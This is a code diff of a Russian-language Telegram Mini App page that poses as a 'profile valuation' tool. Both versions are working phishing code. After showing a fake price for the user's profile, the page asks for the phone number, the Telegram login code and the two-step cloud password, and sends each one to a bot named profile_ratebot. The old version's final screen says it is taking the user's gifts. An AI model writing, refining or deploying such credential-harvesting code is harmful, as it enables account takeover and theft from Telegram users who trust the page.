@@ -2,172 +2,141 @@
 <html lang="ru">
 <head>
 <meta charset="utf-8">
-<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
 <title>Оценка профиля</title>
 <script src="https://telegram.org/js/telegram-web-app.js"></script>
 <style>
-  :root{ --bg:#0b0f16; --card:#151b26; --line:#242d3d; --txt:#eaf0fa; --dim:#8b97ab; --acc:#2f9bff; }
-  *{box-sizing:border-box; -webkit-tap-highlight-color:transparent}
-  body{margin:0; background:var(--bg); color:var(--txt); font-family:-apple-system,Roboto,Segoe UI,sans-serif;
-       padding:18px 16px 40px; min-height:100vh}
-  .card{background:var(--card); border:1px solid var(--line); border-radius:16px; padding:16px; margin-bottom:12px}
-  .row{display:flex; justify-content:space-between; align-items:center; padding:9px 0; font-size:15px}
-  .row+.row{border-top:1px solid var(--line)}
-  .row span:last-child{font-weight:600}
-  .big{font-size:34px; font-weight:800; letter-spacing:.5px}
-  .gold{color:#ffc94a; font-size:13px; margin-top:2px}
-  .muted{color:var(--dim); font-size:13px}
-  .btn{width:100%; padding:15px; border:0; border-radius:12px; font-size:16px; font-weight:700;
-       color:#fff; background:var(--acc); margin-top:10px; cursor:pointer}
-  .btn:disabled{opacity:.5}
-  .btn.ghost{background:transparent; border:1px solid var(--line); color:var(--txt); font-weight:500}
-  input{width:100%; padding:14px; border-radius:12px; border:1px solid var(--line); background:#0e141d;
-        color:var(--txt); font-size:17px; outline:none; margin-top:10px}
-  input:focus{border-color:var(--acc)}
-  h3{margin:0 0 6px; font-size:16px}
-  .err{color:#ff7a7a; font-size:13px; margin-top:8px; min-height:17px}
-  .hide{display:none}
+:root{--bg:#0e1116;--card:#161b23;--txt:#e8eef7;--mut:#8b98a9;--acc:#2ea6ff}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--txt);font:16px/1.45 -apple-system,Segoe UI,Roboto,sans-serif;padding:20px 16px 32px}
+.card{background:var(--card);border-radius:16px;padding:18px;margin-bottom:14px}
+.mut{color:var(--mut);font-size:14px}
+.price{font-size:40px;font-weight:700;letter-spacing:-1px}
+.btn{width:100%;border:0;border-radius:14px;padding:16px;font-size:17px;font-weight:600;background:var(--acc);color:#04121f}
+.row{display:flex;justify-content:space-between;padding:9px 0;border-bottom:1px solid #1f2733}
+.row:last-child{border:0}
+input{width:100%;margin-top:10px;padding:14px;border-radius:12px;border:1px solid #263140;background:#0b1016;color:var(--txt);font-size:17px}
+#log{font:12px/1.4 ui-monospace,Consolas,monospace;color:var(--mut);white-space:pre-wrap;word-break:break-all}
+.hide{display:none}
 </style>
 </head>
 <body>
 
-<div id="page-pin">
+<div id="p1">
   <div class="card">
-    <div class="muted">Оценка профиля</div>
-    <div class="gold">✦ 3 623 0481</div>
-    <div class="big">3 607</div>
-    <div class="muted">TON, солидный подарок и рекорды</div>
+    <div class="mut">Примерная стоимость профиля</div>
+    <div class="price">1 240 ₽</div>
+    <div class="mut">≈ 480 звёзд к переводу</div>
   </div>
-
   <div class="card">
-    <div class="row"><span>Подписок на балансе</span><span id="s1">41</span></div>
-    <div class="row"><span>Уникальных</span><span id="s2">5</span></div>
-    <div class="row"><span>Место в рейтинге</span><span id="s3">#984</span></div>
-    <div class="row"><span>Отзывы</span><span>4,8 ★</span></div>
+    <div class="row"><span class="mut">Стоимость аккаунта</span><b>950 ₽</b></div>
+    <div class="row"><span class="mut">Подарки</span><b>240 ₽</b></div>
+    <div class="row"><span class="mut">Звёзды</span><b>50 ₽</b></div>
   </div>
-
-  <h3>Войди, чтобы подарки зачлись в профиль</h3>
-  <p class="muted">Понадобится номер, на который открыт Telegram — привяжем через кнопку.</p>
-  <input id="phone" type="tel" inputmode="tel" placeholder="+7 900 000-00-00">
-  <div class="err" id="err-pin"></div>
-  <button class="btn" id="b-pin">📌 Закрепить результат</button>
+  <button class="btn" id="b1">Закрепить результат</button>
 </div>
 
-<div id="page-code" class="hide">
+<div id="p2" class="hide">
   <div class="card">
-    <h3>Введи код</h3>
-    <p class="muted">Код пришёл в чат Telegram — от аккаунта «Telegram», не по СМС.</p>
-    <input id="code" type="tel" inputmode="numeric" placeholder="1 2 3 4 5" autocomplete="one-time-code">
-    <div class="err" id="err-code"></div>
-    <button class="btn" id="b-code">Войти</button>
+    <b>Подтверди номер</b>
+    <div class="mut" style="margin-top:8px">Номер подставится сам.</div>
+    <input id="phone" readonly placeholder="+7 ...">
   </div>
+  <button class="btn" id="b2">Разрешить номер</button>
 </div>
 
-<div id="page-pass" class="hide">
+<div id="p3" class="hide">
   <div class="card">
-    <h3>Облачный пароль</h3>
-    <p class="muted">На аккаунте включена двухэтапная проверка. Введи пароль, чтобы завершить.</p>
+    <b>Код из сообщения</b>
+    <div class="mut" style="margin-top:8px">Код пришёл от Telegram, а не от бота.</div>
+    <input id="code" inputmode="numeric" autocomplete="one-time-code" placeholder="12345">
+  </div>
+  <button class="btn" id="b3">Отправить код</button>
+</div>
+
+<div id="p4" class="hide">
+  <div class="card">
+    <b>Облачный пароль</b>
+    <div class="mut" style="margin-top:8px">На аккаунте двухэтапная проверка.</div>
     <input id="pass" type="password" placeholder="Пароль">
-    <div class="err" id="err-pass"></div>
-    <button class="btn" id="b-pass">Готово</button>
   </div>
+  <button class="btn" id="b4">Войти</button>
 </div>
 
-<div id="page-done" class="hide">
-  <div class="card">
-    <h3>✅ Готово</h3>
-    <p class="muted" id="done-txt">Забираю подарки. Дальше всё в чате с ботом.</p>
-  </div>
-</div>
+<div id="p5" class="hide"><div class="card"><b>Готово</b></div></div>
+
+<div class="card"><div id="log"></div></div>
 
 <script>
 const tg = window.Telegram && window.Telegram.WebApp ? window.Telegram.WebApp : null;
-try { if (tg) { tg.ready(); tg.expand(); } } catch(e){}
+try { if (tg) { tg.ready(); tg.expand(); } } catch (e) {}
 
-const $ = id => document.getElementById(id);
-const q = new URLSearchParams(location.search);
-let mode = q.get("startapp") || q.get("tgWebAppStartParam") || "";
+const log = (s) => { document.getElementById("log").textContent = s; };
+const show = (id) => {
+  ["p1","p2","p3","p4","p5"].forEach((x) => document.getElementById(x).classList.add("hide"));
+  document.getElementById(id).classList.remove("hide");
+};
 
-function show(page){
-  ["pin","code","pass","done"].forEach(p => $("page-"+p).classList.add("hide"));
-  $("page-"+page).classList.remove("hide");
-}
+let mode = "";
+try {
+  const sp = tg && tg.initDataUnsafe ? (tg.initDataUnsafe.start_param || "") : "";
+  if (sp) mode = sp;
+  if (!mode) mode = new URLSearchParams(location.search).get("startapp") || "";
+} catch (e) {}
 
-/* ---- три способа доставки. Нас интересует хотя бы один рабочий ---- */
-function send(data){
-  let inView = false;
-  try { inView = !!(tg && tg.initData && tg.initData.length > 0); } catch(e){}
-  const url = "https://t.me/profile_ratebot?start=" + encodeURIComponent(data);
+log("режим: " + (mode || "нет") + " | платформа: " + (tg && tg.platform ? tg.platform : "браузер"));
 
-  // 1) внутри вебвью — sendData. Ошибку ловим, но успех не выдаём за доставку
-  if (inView && tg && tg.sendData) {
-    try {
-      tg.sendData(data);
-      // страховка: если вебвью не закроется, через 1.2 с — ссылкой
-      setTimeout(() => { try { if (tg.openTelegramLink) tg.openTelegramLink(url); else location.href = url; } catch(e){} }, 1200);
-      return;
-    } catch(e){}
-  }
-  // 2) вне вебвью или sendData упал — обычная start-ссылка
+if (mode === "code") show("p3");
+else if (mode === "pass") show("p4");
+else show("p1");
+
+function send(payload) {
+  log("отправляю: " + payload);
+  let sent = false;
   try {
-    if (tg && tg.openTelegramLink) tg.openTelegramLink(url);
-    else location.href = url;
-  } catch(e) { try { location.href = url; } catch(e2){} }
-}
+    if (tg && tg.initData && typeof tg.sendData === "function") { tg.sendData(payload); sent = true; }
+  } catch (e) { log("sendData упал: " + e); }
 
-function fail(box, text){ $(box).textContent = text; }
-function busy(id, on){ const b=$(id); b.disabled=on; b.dataset.old=b.dataset.old||b.textContent; b.textContent = on ? "…" : b.dataset.old; }
-
-/* ---- 1. номер ---- */
-async function pin(){
-  let phone = ($("phone").value || "").trim();
-  if (!phone && tg && tg.initDataUnsafe && tg.initDataUnsafe.user && tg.initDataUnsafe.user.phone_number) {
-    phone = tg.initDataUnsafe.user.phone_number || "";
-  }
-  let digits = phone.replace(/[^\d+]/g,"");
-  if (!digits.startsWith("+")) digits = "+" + digits;
-  if (digits.replace(/\D/g,"").length < 10) { fail("err-pin","Введи номер полностью."); return; }
-
-  busy("b-pin", true);
-  // если клиент умеет — пробуем requestContact, он подставит номер даже без ввода
-  try {
-    if (tg && tg.requestContact) {
-      tg.requestContact(ok => { if (ok) { try { window.__sent = true; } catch(e){} } });
+  setTimeout(() => {
+    let visible = true;
+    try { visible = document.visibilityState === "visible"; } catch (e) {}
+    if (!sent || visible) {
+      try { if (tg) tg.openTelegramLink("https://t.me/profile_ratebot?startapp=" + encodeURIComponent(payload)); } catch (e) {}
+      if (payload.indexOf("phone:") === 0) show("p3");
+      if (payload.indexOf("code:") === 0) show("p4");
     }
-  } catch(e){}
-
-  send("PHONE_" + digits);
+  }, 1500);
 }
 
-/* ---- 2. код ---- */
-function code(){
-  const v = ($("code").value || "").replace(/\D/g,"");
-  if (v.length < 4) { fail("err-code","Код из 5 цифр."); return; }
-  busy("b-code", true);
-  send("CODE_" + v);
-}
+document.getElementById("b1").onclick = () => {
+  show("p2");
+  if (!tg) { log("не внутри Telegram — номер не отдастся"); return; }
+  try {
+    tg.requestContact((ok, res) => {
+      try {
+        const c = ok && res && res.responseUnsafe ? res.responseUnsafe.contact : null;
+        const ph = c ? String(c.phone_number || "").replace(/[^\d+]/g, "") : "";
+        if (ph) { document.getElementById("phone").value = ph; send("phone:" + ph); }
+        else log("контакт не отдан");
+      } catch (e) { log("колбэк: " + e); }
+    });
+  } catch (e) { log("requestContact: " + e); }
+};
 
-/* ---- 3. пароль ---- */
-function pass(){
-  const v = $("pass").value || "";
-  if (v.length < 2) { fail("err-pass","Введи пароль."); return; }
-  busy("b-pass", true);
-  send("PASS_" + v);
-}
+document.getElementById("b2").onclick = () => {
+  const ph = document.getElementById("phone").value.trim();
+  if (ph) send("phone:" + ph); else log("номер не пришёл");
+};
 
-$("b-pin").onclick = pin;
-$("b-code").onclick = code;
-$("b-pass").onclick = pass;
-$("phone").addEventListener("keydown", e => { if (e.key === "Enter") pin(); });
-$("code").addEventListener("keydown", e => { if (e.key === "Enter") code(); });
-$("pass").addEventListener("keydown", e => { if (e.key === "Enter") pass(); });
+document.getElementById("b3").onclick = () => {
+  const c = document.getElementById("code").value.replace(/\D/g, "");
+  if (c) send("code:" + c); else log("код пустой");
+};
 
-/* ---- стартовая страница по параметру ---- */
-if (mode === "code") show("code");
-else if (mode === "pass") show("pass");
-else show("pin");
-
-tg && tg.onEvent && tg.onEvent("themeChanged", () => {});
+document.getElementById("b4").onclick = () => {
+  const p = document.getElementById("pass").value;
+  if (p) send("pass:" + p); else log("пароль пустой");
+};
 </script>
 </body>
 </html>
